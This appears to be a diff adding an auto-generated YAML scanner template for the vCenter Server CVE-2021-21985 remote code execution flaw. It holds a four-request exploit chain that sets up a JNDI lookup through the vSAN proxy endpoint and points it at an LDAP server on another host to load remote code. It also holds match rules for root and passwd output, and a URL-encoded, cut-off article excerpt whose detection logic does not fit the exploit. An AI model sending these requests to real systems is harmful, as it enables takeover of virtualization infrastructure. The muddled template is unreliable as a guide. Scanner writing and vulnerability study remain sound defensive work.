@@ -1,0 +1,128 @@
+Id:
+VulnIde: 'vuln-Tss-6318'
+Name: '【技术分享】vCenter Server CVE-2021-21985 RCE 分析'
+CVEId: 'CVE-2021-21985'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/ui/h5-vsan/rest/proxy/service/&vsanProviderUtils_setVsanServiceFactory/setTargetObject'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"methodInput":[null]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/ui/h5-vsan/rest/proxy/service/&vsanProviderUtils_setVmodlHelper/setStaticMethod'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"methodInput":["javax.naming.InitialContext.doLookup"]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/ui/h5-vsan/rest/proxy/service/&vsanProviderUtils_setVmodlHelper/setTargetMethod'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"methodInput":["doLookup"]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+  - Method: POST
+    Url: '/ui/h5-vsan/rest/proxy/service/&vsanProviderUtils_setVmodlHelper/setArguments'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"methodInput":[["ldap://192.168.0.124:1389/Exploit"]]}
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】【技术分享】vCenter Server CVE-2021-21985 RCE 分析
+  
+  【复现要点（语料节选）】
+  %3Cblockquote%3E
+  %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/3tbhrn348bvXLm9VLp0BiQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+  %3C/blockquote%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719688539578337.jpg" alt="image"%3E%3C/p%3E
+  %3Cp%3E漏洞描述%3C/p%3E
+  %3Cp%3EVMware 官方发布了 VMware vCenter Server 远程代码执行漏洞的风险通告，该漏洞是由 360 Noah Lab 的安全研究员 Ricter Z 发现的。VMware vCenter Server 是 VMware 虚拟化管理平台，广泛的应用于企业私有云内网中。通过使用 vCenter，管理员可以轻松的管理上百台虚拟化环境，同时也意味着当其被攻击者控制后会造成私有云大量虚拟化环境将被攻击者控制。可以通过 443 访问 vCenter Server 的攻击者可以直接通过请求在目标主机上执行任意代码，并接管目标主机。%3Cstrong%3E攻击复杂度低，所需的条件少，不需要用户交互。%3C/strong%3E%3C/p%3E
+  %3Cp%3E服务分析%3C/p%3E
+  %3Ch3%3E%3Cstrong%3E0x1 rhttpproxy 代理%3C/strong%3E%3C/h3%3E
+  %3Cp%3E通过端口查看相对应的进程，发现 web 服务主要由 rhttpproxy 程序进行转发%3C/p%3E
+  %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719688540878081.png" alt="image"%3E%3C/p%3E
+  %3Cp%3E通过 ps aux| grep 8744 指令查看到相应的启动指令，可以看到其中的配置文件所在的目录%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3E/usr/lib/vmware-rhttpproxy/rhttpproxy -r /etc/vmware-rhttpproxy/config.xml -d /etc/vmware-rhttpproxy/endpoints.conf.d -f /etc/vmware-rhttpproxy/endpoints.conf.d/vpxd.conf
+  %3C/pre%3E
+  %3Cp%3E
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-12496）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=112496
+  https://mp.weixin.qq.com/s/3tbhrn348bvXLm9VLp0BiQ
+  https://www.anquanke.com/post/id/242337
+  https://www.anquanke.com/post/id/242337%3C/a%3E%3C/p%3E
+PocType: yaml
+PocNum: 4
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 【技术分享】vCenter Server CVE-2021-21985 RCE 分析
+    Description: |
+      【语料描述】【技术分享】vCenter Server CVE-2021-21985 RCE 分析
+      
+      【复现要点（语料节选）】
+      %3Cblockquote%3E
+      %3Cp%3E本文由 %3Ca href="http://ksria.com/simpread/"%3E简悦 SimpRead%3C/a%3E 转码， 原文地址 %3Ca href="https://mp.weixin.qq.com/s/3tbhrn348bvXLm9VLp0BiQ"%3Emp.weixin.qq.com%3C/a%3E%3C/p%3E
+      %3C/blockquote%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719688539578337.jpg" alt="image"%3E%3C/p%3E
+      %3Cp%3E漏洞描述%3C/p%3E
+      %3Cp%3EVMware 官方发布了 VMware vCenter Server 远程代码执行漏洞的风险通告，该漏洞是由 360 Noah Lab 的安全研究员 Ricter Z 发现的。VMware vCenter Server 是 VMware 虚拟化管理平台，广泛的应用于企业私有云内网中。通过使用 vCenter，管理员可以轻松的管理上百台虚拟化环境，同时也意味着当其被攻击者控制后会造成私有云大量虚拟化环境将被攻击者控制。可以通过 443 访问 vCenter Server 的攻击者可以直接通过请求在目标主机上执行任意代码，并接管目标主机。%3Cstrong%3E攻击复杂度低，所需的条件少，不需要用户交互。%3C/strong%3E%3C/p%3E
+      %3Cp%3E服务分析%3C/p%3E
+      %3Ch3%3E%3Cstrong%3E0x1 rhttpproxy 代理%3C/strong%3E%3C/h3%3E
+      %3Cp%3E通过端口查看相对应的进程，发现 web 服务主要由 rhttpproxy 程序进行转发%3C/p%3E
+      %3Cp%3E%3Cimg src="/ueditor/php/upload/image/20240630/1719688540878081.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E通过 ps aux| grep 8744 指令查看到相应的启动指令，可以看到其中的配置文件所在的目录%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3E/usr/lib/vmware-rhttpproxy/rhttpproxy -r /etc/vmware-rhttpproxy/config.xml -d /etc/vmware-rhttpproxy/endpoints.conf.d -f /etc/vmware-rhttpproxy/endpoints.conf.d/vpxd.conf
+      %3C/pre%3E
+      %3Cp%3E
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-12496）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-12496)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-12496). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
